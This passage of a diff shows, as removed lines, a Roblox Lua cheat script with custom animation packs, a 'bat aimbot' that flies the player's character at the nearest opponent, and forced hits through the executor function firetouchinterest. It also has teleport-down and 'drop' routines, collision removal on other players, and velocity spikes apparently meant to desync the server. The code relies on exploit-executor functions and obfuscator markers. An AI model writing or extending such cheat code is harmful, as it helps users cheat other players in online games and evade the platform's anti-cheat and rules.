-        ["Adidas Sports"]={{18537376492,18537371272},18537392113,18537384940,18537380791,18537367238,18537363391,18537389531,18537387180},
-        ["Adidas Community"]={{122257458498464,102357151005774},122150855457006,82598234841035,75290611992385,98600215928904,88763136693023,133308483266208,109346520324160},
-        ["Adidas Aura"]={{110211186840347,114191137265065},83842218823011,118320322718866,109996626521204,95603166884636,97824616490448,134530128383903,94922130551805},
-        ["Wicked Popular"]={{118832222982049,76049494037641},92072849924640,72301599441680,104325245285198,121152442762481,131326830509784,99384245425157,113199415118199},
-        ["Dancing Through Life"]={{92849173543269,132238900951109},73718308412641,135515454877967,78508480717326,78147885297412,129447497744818,110657013921774,129183123083281},
-        ["Catwalk Glam"]={{133806214992291,94970088341563},109168724482748,81024476153754,116936326516985,92294537340807,119377220967554,134591743181628,98854111361360},
-        ["No Boundaries"]={{18747067405,18747063918},18747074203,18747070484,18747069148,18747062535,18747060903,18747073181,18747071682},
-        ["Amazon Unboxed"]={{98281136301627,98281136301627},90478085024465,134824450619865,121454505477205,94788218468396,121145883950231,105962919001086,129126268464847},
-        NFL={{92080889861410,74451233229259},110358958299415,117333533048078,119846112151352,129773241321032,134630013742019,132697394189921,79090109939093},
-        Mage={{10921144709,10921145797},10921152678,10921148209,10921149743,10921148939,10921143404,10921150788,10921151661},
-        Superhero={{10921288909,10921290167},10921298616,10921291831,10921294559,10921293373,10921286911,10921295495,10921297391},
-        Robot={{616088211,616089559},616095330,616091570,616090535,616087089,616086039,616092998,616094091},
-        Bubbly={{910004836,910009958},910034870,910025107,910016857,910001910,909997997,910028158,910030921},
-        Cartoon={{742637544,742638445},742640026,742638842,742637942,742637151,742636889,742639220,742639812},
-        Ninja={{656117400,656117400},656121766,656118852,656117878,656115606,656114359,656119721,656121397},
-        Levitate={{616006778,616006778},616013216,616013216,616008936,616005863,616003713,616011509,616012453},
-    }
-    _G._RaVeAnimationOriginals = _G._RaVeAnimationOriginals or setmetatable({}, {__mode="k"})
-
-    _G._RaVeApplyAnimationPack = function(name)
-        name = name or "Off"
-        _G._AdaptAnimPack = name
-        _G._VynxAnimPack  = name
-        local char = LP.Character
-        local animate = char and char:FindFirstChild("Animate")
-        if not animate then return end
-        local function ref(folder, child) local f=animate:FindFirstChild(folder); return f and f:FindFirstChild(child) end
-        local refs={ref("idle","Animation1"),ref("idle","Animation2"),ref("walk","WalkAnim"),ref("run","RunAnim"),ref("jump","JumpAnim"),ref("fall","FallAnim"),ref("climb","ClimbAnim")}
-        if not _G._RaVeAnimationOriginals[char] then
-            local original={}
-            for i,a in ipairs(refs) do original[i]=a and a.AnimationId or nil end
-            _G._RaVeAnimationOriginals[char]=original
-        end
-        local values=_G._RaVeAnimationOriginals[char]
-        local pack=_G._RaVeAnimationPacks[name]
-        if pack then values={"rbxassetid://"..pack[1][1],"rbxassetid://"..pack[1][2],"rbxassetid://"..pack[2],"rbxassetid://"..pack[3],"rbxassetid://"..pack[4],"rbxassetid://"..pack[5],"rbxassetid://"..pack[6]} end
-        local hum=char:FindFirstChildOfClass("Humanoid")
-        if hum then for _,track in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() track:Stop(0) end) end end
-        for i,a in ipairs(refs) do if a and values and values[i] then a.AnimationId=values[i] end end
-        pcall(function() animate.Disabled=true; task.wait(); animate.Disabled=false end)
-    end
-
-    _G._RaVeApplySelectedAnimation = function(name)
-        name = name or "Off"
-        if _G._AdaptUnwalk and _G._AdaptUnwalk.enabled and name ~= "Unwalk" then
-            _G._AdaptUnwalk.enabled = false
-            pcall(_G._AdaptStopUnwalk)
-        end
-        if _G._AdaptTryHard and _G._AdaptTryHard.enabled and name ~= "Try Hard" then
-            _G._AdaptTryHard.enabled = false
-            pcall(_G._AdaptStopTryHard)
-        end
-        if name == "Unwalk" then
-            _G._AdaptAnimPack = "Unwalk"; _G._VynxAnimPack = "Unwalk"
-            Enabled.Unwalk = true
-            if _G._AdaptUnwalk then _G._AdaptUnwalk.enabled = true end
-            task.spawn(function() pcall(_G._AdaptStartUnwalk) end)
-            return
-        end
-        Enabled.Unwalk = false
-        if name == "Try Hard" then
-            _G._AdaptAnimPack = "Try Hard"; _G._VynxAnimPack = "Try Hard"
-            if _G._AdaptTryHard then _G._AdaptTryHard.enabled = true end
-            task.spawn(function() pcall(_G._AdaptApplyTryHard) end)
-            return
-        end
-        pcall(_G._RaVeApplyAnimationPack, name)
-    end
-
-    hubConnect(LP.CharacterAdded, function(char)
-        if _G._AdaptUnwalk.enabled then task.wait(0.5); pcall(_G._AdaptStartUnwalk) end
-        if _G._AdaptTryHard.enabled then
-            task.wait(0.5)
-            if _G._AdaptTryHardSave then pcall(_G._AdaptTryHardSave, char) end
-            if _G._AdaptTryHardApplyPack then pcall(_G._AdaptTryHardApplyPack, char) end
-        end
-        local sel = _G._VynxAnimPack
-        if sel and sel ~= "Off" and sel ~= "Unwalk" and sel ~= "Try Hard" then
-            task.wait(0.2); pcall(_G._RaVeApplyAnimationPack, sel)
-        end
-    end)
-
-    startUnwalk = function()
-        Enabled.Unwalk = true
-        _G._AdaptUnwalk.enabled = true
-        _G._VynxAnimPack = "Unwalk"; _G._AdaptAnimPack = "Unwalk"
-        if _G._VynxRefreshAnimPack then pcall(_G._VynxRefreshAnimPack) end
-        pcall(_G._AdaptStartUnwalk)
-    end
-    stopUnwalk = function()
-        Enabled.Unwalk = false
-        pcall(_G._AdaptStopUnwalk)
-        if _G._VynxAnimPack == "Unwalk" then
-            _G._VynxAnimPack = "Off"; _G._AdaptAnimPack = "Off"
-            if _G._VynxRefreshAnimPack then pcall(_G._VynxRefreshAnimPack) end
-        end
-    end
-
-    _G._VexDuelsAnimPackRuntime = {
-        Destroy = function()
-            pcall(_G._AdaptStopTryHard)
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsAnimPackRuntime = nil
-        end,
-    }
-
-    if _G._VynxAnimPack and _G._VynxAnimPack ~= "Off" then
-        task.spawn(function() pcall(_G._RaVeApplySelectedAnimation, _G._VynxAnimPack) end)
-    end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsBatAimbotRuntime and _G._VexDuelsBatAimbotRuntime.Destroy then
-        pcall(_G._VexDuelsBatAimbotRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-    local Conns = {}
-
-    local BAT_SLAP_LIST = {
-        "Bat", "Slap", "Iron Slap", "Gold Slap", "Diamond Slap",
-        "Emerald Slap", "Ruby Slap", "Dark Matter Slap", "Flame Slap",
-        "Nuclear Slap", "Galaxy Slap", "Glitched Slap",
-    }
-
-    local function findBat()
-        local char = LP.Character; if not char then return nil end
-        for _, name in ipairs(BAT_SLAP_LIST) do
-            local t = char:FindFirstChild(name)
-            if t and t:IsA("Tool") then return t end
-        end
-        local bp = LP:FindFirstChildOfClass("Backpack")
-        if bp then
-            for _, name in ipairs(BAT_SLAP_LIST) do
-                local t = bp:FindFirstChild(name)
-                if t and t:IsA("Tool") then
-                    local hum = char:FindFirstChildOfClass("Humanoid")
-                    if hum then pcall(function() hum:EquipTool(t) end) end
-                    return t
-                end
-            end
-        end
-        for _, ch in ipairs(char:GetChildren()) do
-            if ch:IsA("Tool") and (ch.Name:lower():find("bat") or ch.Name:lower():find("slap")) then
-                return ch
-            end
-        end
-        local bp2 = LP:FindFirstChild("Backpack")
-        if bp2 then for _, t in ipairs(bp2:GetChildren()) do
-            if t:IsA("Tool") and (t.Name:lower():find("bat") or t.Name:lower():find("slap")) then return t end
-        end end
-        return nil
-    end
-
-    local BYPASS_CHASE_SPEED = 58.76
-    local BYPASS_HIT_DIST    = 8
-    local BYPASS_SWING_CD    = 0.15
-    local bypassHitCD = false
-
-    local function bypassSwing()
-        if bypassHitCD then return end
-        bypassHitCD = true
-        pcall(function()
-            local char = LP.Character
-            if not char then return end
-            local bat = findBat()
-            if not bat then return end
-            if bat.Parent ~= char then
-                local hum = char:FindFirstChildOfClass("Humanoid")
-                if hum then pcall(function() hum:EquipTool(bat) end) end
-            end
-            pcall(function() bat:Activate() end)
-
-            local handle = bat:FindFirstChild("Handle")
-            if not (handle and firetouchinterest) then return end
-            local myHRP = char:FindFirstChild("HumanoidRootPart")
-            if not myHRP then return end
-            for _, plr in ipairs(Players:GetPlayers()) do
-                if plr ~= LP and plr.Character then
-                    local tHRP = plr.Character:FindFirstChild("HumanoidRootPart")
-                    if tHRP and (tHRP.Position - myHRP.Position).Magnitude <= BYPASS_HIT_DIST then
-                        for _, part in ipairs(plr.Character:GetChildren()) do
-                            if part:IsA("BasePart") then
-                                pcall(function()
-                                    firetouchinterest(handle, part, 0)
-                                    firetouchinterest(handle, part, 1)
-                                end)
-                            end
-                        end
-                    end
-                end
-            end
-        end)
-        task.delay(BYPASS_SWING_CD, function() bypassHitCD = false end)
-    end
-
-    local function closestPlayerRoot()
-        local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-        if not root then return nil end
-        local best, bd = nil, math.huge
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP and p.Character then
-                local tr = p.Character:FindFirstChild("HumanoidRootPart")
-                local hm = p.Character:FindFirstChildOfClass("Humanoid")
-                if tr and hm and hm.Health > 0 then
-                    local d = (tr.Position - root.Position).Magnitude
-                    if d < bd then bd = d; best = tr end
-                end
-            end
-        end
-        return best
-    end
-
-    local function closestPlayerRootAndDist()
-        local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-        if not root then return nil, math.huge end
-        local best, bd = nil, math.huge
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP and p.Character then
-                local tr = p.Character:FindFirstChild("HumanoidRootPart")
-                local hm = p.Character:FindFirstChildOfClass("Humanoid")
-                if tr and hm and hm.Health > 0 then
-                    local d = (tr.Position - root.Position).Magnitude
-                    if d < bd then bd = d; best = tr end
-                end
-            end
-        end
-        return best, bd
-    end
-
-    local AIMBOT_ATTACHMENT_NAME = "AceAimbotMoveAttachment"
-    local AIMBOT_MOVER_NAME = "AceAimbotMoveVelocity"
-    local function clearAimbotMoverOn(root)
-        local mover = root and root:FindFirstChild(AIMBOT_MOVER_NAME)
-        if mover and mover:IsA("LinearVelocity") then mover:Destroy() end
-        local attachment = root and root:FindFirstChild(AIMBOT_ATTACHMENT_NAME)
-        if attachment and attachment:IsA("Attachment") then attachment:Destroy() end
-    end
-    _G._AceClearAimbotMover = function()
-        local char = LP.Character
-        clearAimbotMoverOn(char and char:FindFirstChild("HumanoidRootPart"))
-    end
-
-
-    local function aimbotSpeed()
-        if Spd.family == "lagger" then
-            return tonumber(_G._VezyBatAimbotSpeedLagger) or 56.5
-        elseif Spd.family == "custom" then
-            return tonumber(_G._VezyBatAimbotSpeedCustom) or 56.5
-        end
-        return tonumber(_G._VezyBatAimbotSpeed) or 56.5
-    end
-    local function aimbotGateBlocked()
-        if _G._VynxSafeMode ~= true then return false end
-        if _G._RaVeSafeMode and _G._RaVeSafeMode.IsLocked then
-            local ok, locked = pcall(_G._RaVeSafeMode.IsLocked)
-            if ok then return locked == true end
-        end
-        return false
-    end
-    local function aimbotOn()
-        return autoBatToggled == true or _G._VezyBatAimbotOn == true
-    end
-    local function swingOn()
-        return autoSwingEnabled == true or _G._VezyAutoSwingEnabled == true
-    end
-    local function usesBypassLoop()
-        return _G._VezyBatAimbotMode == "old"
-    end
-
-    -- The speed engine and the speed ESP both drive off the walk/carry profile.
-    -- While the aimbot is flying the character they must use the aimbot speed
-    -- for the current speed family instead, or the carry speed clamps it.
-    _G._VexDuelsGetAimbotSpeed = function()
-        if not aimbotOn() or aimbotGateBlocked() then return nil end
-        local spd
-        if usesBypassLoop() then
-            spd = tonumber(_G._VezyBypassChaseSpeed) or aimbotSpeed()
-        else
-            spd = aimbotSpeed()
-        end
-        spd = tonumber(spd)
-        if spd and spd > 0 then return spd end
-        return nil
-    end
-
-    local ZBAT_SPEED        = 56
-    local ZBAT_VERT_SPEED   = 52
-    local ZBAT_DIST         = -2.8
-    local ZBAT_HEIGHT       = 4.75
-    local ZBAT_VERT_OFFSET  = 1
-    local ZBAT_TURN_SPEED   = 285
-    local ZBAT_MAX_TURN_RATE = 28
-
-    local function startBatAimbot()
-        _G._AdaptTPMirrorEnabled = (_G._VynxMirrorTPDown == true) or (desyncEnabled == true)
-        if Conns.aimbot then Conns.aimbot:Disconnect(); Conns.aimbot = nil end
-        if Conns.aimbotNew then Conns.aimbotNew:Disconnect(); Conns.aimbotNew = nil end
-        _G._AdaptNormalAimbot = _G._AdaptNormalAimbot or { target = nil, swingCooldown = false }
-        local aimbotState = _G._AdaptNormalAimbot
-        aimbotState.target = nil
-        aimbotState.swingCooldown = false
-        aimbotState.equipped = false
-        local hum0 = LP.Character and LP.Character:FindFirstChildOfClass("Humanoid")
-        if hum0 then hum0.AutoRotate = false end
-
-        Conns.aimbot = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if not aimbotOn() or usesBypassLoop() then return end
-            if aimbotGateBlocked() then pcall(_G._AceClearAimbotMover); return end
-            local char = LP.Character
-            local hum  = char and char:FindFirstChildOfClass("Humanoid")
-            local root = char and char:FindFirstChild("HumanoidRootPart")
-            if not root or not hum then return end
-
-            if not aimbotState.equipped then
-                aimbotState.equipped = true
-                if not char:FindFirstChildOfClass("Tool") then
-                    local b = findBat()
-                    if b then pcall(function() hum:EquipTool(b) end) end
-                end
-            end
-
-            local target = closestPlayerRoot()
-            aimbotState.target = target
-            if not target then hum.AutoRotate = true; return end
-
-            local tv = target.AssemblyLinearVelocity or Vector3.zero
-            local aimAt = target.Position
-                + tv * math.clamp(tv.Magnitude / 130, 0.05, 0.15)
-                + Vector3.new(0, ZBAT_VERT_OFFSET, 0)
-            hum.AutoRotate = false
-
-            local toAim = aimAt - root.Position
-            local flat  = Vector3.new(toAim.X, 0, toAim.Z)
-            if toAim.Magnitude > 0.01 and flat.Magnitude > 0.01 then
-                local wantYaw = math.deg(math.atan2(-flat.X, -flat.Z))
-                local yawErr  = (wantYaw - root.Orientation.Y + 180) % 360 - 180
-                local yawVel  = math.clamp(math.rad(yawErr) * ZBAT_TURN_SPEED, -ZBAT_MAX_TURN_RATE, ZBAT_MAX_TURN_RATE)
-                root.AssemblyAngularVelocity = Vector3.new(0, yawVel, 0)
-
-                local unit  = flat.Unit
-                local spot  = aimAt + unit * ZBAT_DIST + Vector3.new(0, ZBAT_HEIGHT, 0)
-                local toSpot = spot - root.Position
-                local spotFlat = Vector3.new(toSpot.X, 0, toSpot.Z)
-                local spd   = aimbotSpeed() or ZBAT_SPEED
-                local horiz = (spotFlat.Magnitude > 0.2) and (spotFlat.Unit * spd) or Vector3.zero
-                local vert  = math.clamp(toSpot.Y * 2.5, -ZBAT_VERT_SPEED, ZBAT_VERT_SPEED)
-                root.AssemblyLinearVelocity = Vector3.new(horiz.X, vert, horiz.Z)
-
-                if spotFlat.Magnitude > 0.5 then hum:Move(spotFlat.Unit, false) end
-            end
-
-            local bat = char:FindFirstChildOfClass("Tool") or findBat()
-            if _G._VexDuelsAimbotAutoSwing ~= false and bat and bat.Parent == char and not aimbotState.swingCooldown then
-                aimbotState.swingCooldown = true
-                pcall(function() bat:Activate() end)
-                task.delay(0.08, function()
-                    if _G._AdaptNormalAimbot == aimbotState then aimbotState.swingCooldown = false end
-                end)
-            end
-        end))
-
-        Conns.aimbotNew = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if not aimbotOn() or not usesBypassLoop() then return end
-            if aimbotGateBlocked() then pcall(_G._AceClearAimbotMover); return end
-            local char = LP.Character
-            if not char then return end
-            local root = char:FindFirstChild("HumanoidRootPart")
-            if not root then return end
-            local hum = char:FindFirstChildOfClass("Humanoid")
-            if not hum then return end
-
-            if not char:FindFirstChildOfClass("Tool") then
-                local bat = findBat()
-                if bat then pcall(function() hum:EquipTool(bat) end) end
-            end
-
-            local target, targetDist = closestPlayerRootAndDist()
-            aimbotState.target = target
-            if not target then
-                hum.AutoRotate = true
-                return
-            end
-            hum.AutoRotate = false
-
-            local myPos = root.Position
-            local targetPos = target.Position
-
-            local direction = targetPos - myPos
-            local flatDir = Vector3.new(direction.X, 0, direction.Z)
-            if flatDir.Magnitude > 0 then flatDir = flatDir.Unit else flatDir = Vector3.zero end
-
-            local desiredHeight = targetPos.Y + 3.7
-            local yVel = (desiredHeight - myPos.Y) * 19.5
-            if hum.FloorMaterial ~= Enum.Material.Air then yVel = math.max(yVel, 13) end
-            yVel = math.clamp(yVel, -70, 110)
-
-            local chase = tonumber(_G._VezyBypassChaseSpeed) or aimbotSpeed() or BYPASS_CHASE_SPEED
-            local desiredVel = Vector3.new(flatDir.X * chase, yVel, flatDir.Z * chase)
-            root.AssemblyLinearVelocity = root.AssemblyLinearVelocity:Lerp(desiredVel, 0.8)
-
-            local toTarget = targetPos - myPos
-            if toTarget.Magnitude > 0.1 then
-                local goalCF = CFrame.lookAt(myPos, targetPos)
-                local diffCF = root.CFrame:Inverse() * goalCF
-                local rx, ry, rz = diffCF:ToEulerAnglesXYZ()
-                rx = math.clamp(rx, -2.5, 2.5)
-                ry = math.clamp(ry, -2.5, 2.5)
-                rz = math.clamp(rz, -2.5, 2.5)
-                root.AssemblyAngularVelocity = root.CFrame:VectorToWorldSpace(Vector3.new(rx * 42, ry * 42, rz * 42))
-            end
-
-            if _G._VexDuelsAimbotAutoSwing ~= false and targetDist <= BYPASS_HIT_DIST then bypassSwing() end
-        end))
-    end
-
-    local function stopBatAimbot()
-        _G._AdaptTPMirrorEnabled = (desyncEnabled == true)
-        if Conns.aimbot then Conns.aimbot:Disconnect(); Conns.aimbot = nil end
-        if Conns.aimbotNew then Conns.aimbotNew:Disconnect(); Conns.aimbotNew = nil end
-        if _G._AdaptNormalAimbot then
-            _G._AdaptNormalAimbot.target = nil
-            _G._AdaptNormalAimbot.swingCooldown = false
-            _G._AdaptNormalAimbot.equipped = false
-        end
-        local c = LP.Character; if not c then return end
-        local r = c:FindFirstChild("HumanoidRootPart")
-        local h2 = c:FindFirstChildOfClass("Humanoid")
-        if h2 then
-            h2.AutoRotate = true
-            h2.PlatformStand = false
-            pcall(function() h2:Move(Vector3.zero, false) end)
-            pcall(function() h2:ChangeState(Enum.HumanoidStateType.Running) end)
-        end
-        if r then
-            clearAimbotMoverOn(r)
-            r.Anchored = false
-            r.AssemblyLinearVelocity = Vector3.zero
-            r.AssemblyAngularVelocity = Vector3.zero
-            if sethiddenproperty then pcall(sethiddenproperty, r, "PhysicsRepRootPart", nil) end
-            local cf = r.CFrame
-            local look = cf.LookVector
-            local flatLook = Vector3.new(look.X, 0, look.Z)
-            if flatLook.Magnitude < 0.01 then flatLook = Vector3.new(0, 0, -1) else flatLook = flatLook.Unit end
-            r.CFrame = CFrame.lookAt(cf.Position, cf.Position + flatLook)
-            r.AssemblyLinearVelocity = Vector3.zero
-            r.AssemblyAngularVelocity = Vector3.zero
-        end
-        task.spawn(function()
-            for i = 1, 12 do
-                task.wait(0.05)
-                local c2 = LP.Character; if not c2 then return end
-                local r2 = c2:FindFirstChild("HumanoidRootPart")
-                local h3 = c2:FindFirstChildOfClass("Humanoid")
-                if h3 then
-                    h3.AutoRotate = true
-                    h3.PlatformStand = false
-                end
-                if r2 then r2.AssemblyAngularVelocity = Vector3.zero end
-            end
-        end)
-    end
-
-    local hitCool = false
-    local function tryHitBat()
-        if hitCool then return end; hitCool = true
-        pcall(function()
-            local bat = findBat()
-            if bat then
-                bat:Activate()
-                local ev = bat:FindFirstChildWhichIsA("RemoteEvent")
-                if ev then ev:FireServer() end
-            end
-        end)
-        task.delay(0.08, function() hitCool = false end)
-    end
-
-    local MIRROR_TP_DROP_THRESHOLD = 3
-    local MIRROR_TP_DOWN_Y = -7.00
-    local mirrorTPPreviousY = {}
-    local mirrorTPLastTeleport = 0
-
-    local function mirrorTPAimbotActive()
-        return aimbotOn() or desyncEnabled == true
-    end
-
-    local function mirrorTPTeleportDown()
-        local character = LP.Character
-        local root = character and character:FindFirstChild("HumanoidRootPart")
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not root or not humanoid or humanoid.Health <= 0 then return end
-        local now = tick()
-        if now - mirrorTPLastTeleport < 0.08 then return end
-        mirrorTPLastTeleport = now
-        local _, yaw = root.CFrame:ToEulerAnglesYXZ()
-        root.CFrame = CFrame.new(root.Position.X, MIRROR_TP_DOWN_Y, root.Position.Z) * CFrame.Angles(0, yaw, 0)
-        root.Velocity = Vector3.zero
-        pcall(function() root.AssemblyLinearVelocity = Vector3.zero end)
-    end
-
-    local mirrorTPNextCheck = 0
-    hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-        local now = tick()
-        if now < mirrorTPNextCheck then return end
-        mirrorTPNextCheck = now + 0.10
-        if _G._VynxMirrorTPDown ~= true or not mirrorTPAimbotActive() then
-            table.clear(mirrorTPPreviousY)
-            return
-        end
-        local character = LP.Character
-        local localRoot = character and character:FindFirstChild("HumanoidRootPart")
-        if not localRoot then return end
-        for _, player in ipairs(Players:GetPlayers()) do
-            if player ~= LP and player.Character then
-                local targetRoot = player.Character:FindFirstChild("HumanoidRootPart")
-                local humanoid = player.Character:FindFirstChildOfClass("Humanoid")
-                if targetRoot and humanoid and humanoid.Health > 0 then
-                    local dx = targetRoot.Position.X - localRoot.Position.X
-                    local dz = targetRoot.Position.Z - localRoot.Position.Z
-                    if (dx * dx + dz * dz) <= 64 then
-                        local currentY = targetRoot.Position.Y
-                        local previousY = mirrorTPPreviousY[player.UserId]
-                        if previousY and previousY - currentY >= MIRROR_TP_DROP_THRESHOLD then
-                            pcall(mirrorTPTeleportDown)
-                            table.clear(mirrorTPPreviousY)
-                        end
-                        mirrorTPPreviousY[player.UserId] = currentY
-                    else
-                        mirrorTPPreviousY[player.UserId] = nil
-                    end
-                end
-            end
-        end
-    end))
-
-    _G.VezyStartBatAimbot         = startBatAimbot
-    _G.VezyStopBatAimbot          = stopBatAimbot
-    _G.VezyStartBatAimbotDispatch = startBatAimbot
-    _G._AdaptStartBatAimbot       = startBatAimbot
-    _G._AdaptStopBatAimbot        = stopBatAimbot
-    _G._AdaptTryHitBat            = tryHitBat
-    _G._VexDuelsFindBat              = findBat
-
-    _G._VexDuelsBatAimbotRuntime = {
-        Destroy = function()
-            pcall(stopBatAimbot)
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsBatAimbotRuntime = nil
-        end,
-    }
-
-    if aimbotOn() then startBatAimbot() end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsDropRuntime and _G._VexDuelsDropRuntime.Destroy then
-        pcall(_G._VexDuelsDropRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local Drop = _G._AdaptDrop or { active = false }
-    _G._AdaptDrop = Drop
-
-    local function dropMode()
-        return (_G._VynxDropType == "Stand Drop") and "STAND" or "JUMP"
-    end
-    local function combatLive()
-        return autoBatToggled == true or _G._VezyBatAimbotOn == true
-            or desyncEnabled == true
-    end
-
-    local findBat = _G._VexDuelsFindBat or function()
-        local char = LP.Character; if not char then return nil end
-        for _, t in ipairs(char:GetChildren()) do
-            if t:IsA("Tool") and (t.Name:lower():find("bat") or t.Name:lower():find("slap")) then return t end
-        end
-        local bp = LP:FindFirstChild("Backpack")
-        if bp then for _, t in ipairs(bp:GetChildren()) do
-            if t:IsA("Tool") and (t.Name:lower():find("bat") or t.Name:lower():find("slap")) then return t end
-        end end
-        return nil
-    end
-
-    local function closestPlayerRoot()
-        local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-        if not root then return nil end
-        local best, bd = nil, math.huge
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP and p.Character then
-                local tr = p.Character:FindFirstChild("HumanoidRootPart")
-                local hm = p.Character:FindFirstChildOfClass("Humanoid")
-                if tr and hm and hm.Health > 0 then
-                    local d = (tr.Position - root.Position).Magnitude
-                    if d < bd then bd = d; best = tr end
-                end
-            end
-        end
-        return best
-    end
-
-    local hitCool = false
-    local function tryHitBat()
-        if _G._AdaptTryHitBat then return _G._AdaptTryHitBat() end
-        if hitCool then return end; hitCool = true
-        pcall(function()
-            local bat = findBat()
-            if bat then
-                bat:Activate()
-                local ev = bat:FindFirstChildWhichIsA("RemoteEvent")
-                if ev then ev:FireServer() end
-            end
-        end)
-        task.delay(0.08, function() hitCool = false end)
-    end
-
-    local JUMP_ASCEND_DURATION, JUMP_ASCEND_SPEED = 0.18, 155
-
-    local function runDropJump()
-        if Drop.active then return end
-        Drop.active = true
-        _G._RaVeDropToken = (_G._RaVeDropToken or 0) + 1
-        local dropToken = _G._RaVeDropToken
-        local char = LP.Character
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-        if not char or not root then Drop.active = false; return end
-        local rayParams = _G._RaVeDropRayParams
-        if not rayParams then
-            rayParams = RaycastParams.new()
-            rayParams.FilterType = Enum.RaycastFilterType.Exclude
-            pcall(function() rayParams.RespectCanCollide = true end)
-            _G._RaVeDropRayParams = rayParams
-        end
-        rayParams.FilterDescendantsInstances = { char }
-        local initialFloor = workspace:Raycast(root.Position + Vector3.new(0, 0.35, 0), Vector3.new(0, -2000, 0), rayParams)
-        if not initialFloor then Drop.active = false; return end
-        local savedRotation = root.CFrame.Rotation
-        local savedX, savedZ = root.Position.X, root.Position.Z
-        local startedAt = tick()
-        local conn
-        conn = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-            local r = char and char:FindFirstChild("HumanoidRootPart")
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if dropToken ~= _G._RaVeDropToken or not r or not hum or hum.Health <= 0 then
-                conn:Disconnect()
-                Drop.active = false
-                return
-            end
-            if tick() - startedAt >= JUMP_ASCEND_DURATION then
-                conn:Disconnect()
-                rayParams.FilterDescendantsInstances = { char }
-                local rayResult = workspace:Raycast(r.Position + Vector3.new(0, 0.35, 0), Vector3.new(0, -2000, 0), rayParams)
-                local surface = rayResult or initialFloor
-                if surface then
-                    local offset = hum.HipHeight + (r.Size.Y * 0.5) + 0.20
-                    r.CFrame = CFrame.new(savedX, surface.Position.Y + offset, savedZ) * savedRotation
-                    r.AssemblyLinearVelocity = Vector3.zero
-                    r.AssemblyAngularVelocity = Vector3.zero
-                end
-                Drop.active = false
-                return
-            end
-            r.AssemblyLinearVelocity = Vector3.new(0, JUMP_ASCEND_SPEED, 0)
-        end))
-    end
-
-    local standConns = {}
-    local function runDropStand()
-        if Drop.active then return end
-        Drop.active = true
-        local colConn = RunService.Stepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if not Drop.active then return end
-            for _, p in ipairs(Players:GetPlayers()) do
-                if p ~= LP and p.Character then
-                    for _, part in ipairs(p.Character:GetChildren()) do
-                        if part:IsA("BasePart") then part.CanCollide = false end
-                    end
-                end
-            end
-        end))
-        table.insert(standConns, colConn)
-        local thr = coroutine.create(function()
-            while Drop.active do
-                RunService.Heartbeat:Wait()
-                local c = LP.Character
-                local root = c and c:FindFirstChild("HumanoidRootPart")
-                if not root then break end
-                local vel = root.Velocity
-                root.Velocity = vel * 10000 + Vector3.new(0, 10000, 0)
-                RunService.RenderStepped:Wait()
-                if root and root.Parent then root.Velocity = vel end
-                RunService.Stepped:Wait()
-                if root and root.Parent then root.Velocity = vel + Vector3.new(0, 0.1, 0) end
-            end
-        end)
-        table.insert(standConns, thr)
-        coroutine.resume(thr)
-        task.delay(0.1, function()
-            Drop.active = false
-            for _, c in ipairs(standConns) do
-                if typeof(c) == "RBXScriptConnection" then pcall(function() c:Disconnect() end)
-                elseif type(c) == "thread" then pcall(coroutine.close, c) end
-            end
-            standConns = {}
-        end)
-    end
-
-    local function runDrop()
-        local autoTPWasOn = (_G._VynxAutoTPDownEnabled == true)
-        local savedAutoTPHeight = tonumber(_G._VynxAutoTPDownHeightTrigger) or 20
-        if autoTPWasOn then _G._VynxAutoTPDownEnabled = false end
-        local function restoreAutoTPState()
-            _G._VynxAutoTPDownHeightTrigger = savedAutoTPHeight
-            if _atpBox then _atpBox.Text = tostring(savedAutoTPHeight) end
-            if autoTPWasOn then _G._VynxAutoTPDownEnabled = true end
-        end
-        task.delay(0.75, restoreAutoTPState)
-
-        if dropMode() == "STAND" then runDropStand() else runDropJump() end
-
-        local target = closestPlayerRoot()
-        if target and combatLive() then
-            task.spawn(function()
-                task.wait(0.06)
-                local c = LP.Character; if not c then return end
-                local r = c:FindFirstChild("HumanoidRootPart"); if not r then return end
-                r.AssemblyAngularVelocity = Vector3.zero
-                r.CFrame = CFrame.new(target.Position + Vector3.new(0, 0.9, 0))
-                r.AssemblyLinearVelocity = Vector3.new(0, -200, 0)
-                r.AssemblyAngularVelocity = Vector3.zero
-                tryHitBat()
-                task.wait(0.08)
-                tryHitBat()
-            end)
-        end
-    end
-
-    runDropBrainrot      = runDrop
-    _G._AdaptRunDrop     = runDrop
-    _G._VynxRunDrop      = runDrop
-    _G._AdaptSetDropMode = function(m)
-        _G._VynxDropType = (m == "STAND" or m == "Stand Drop") and "Stand Drop" or "Jump Drop"
-        if _G._VynxRefreshDropType then pcall(_G._VynxRefreshDropType) end
-    end
-
-    _G._VexDuelsDropRuntime = {
-        Destroy = function()
-            Drop.active = false
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsDropRuntime = nil
-        end,
-    }
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
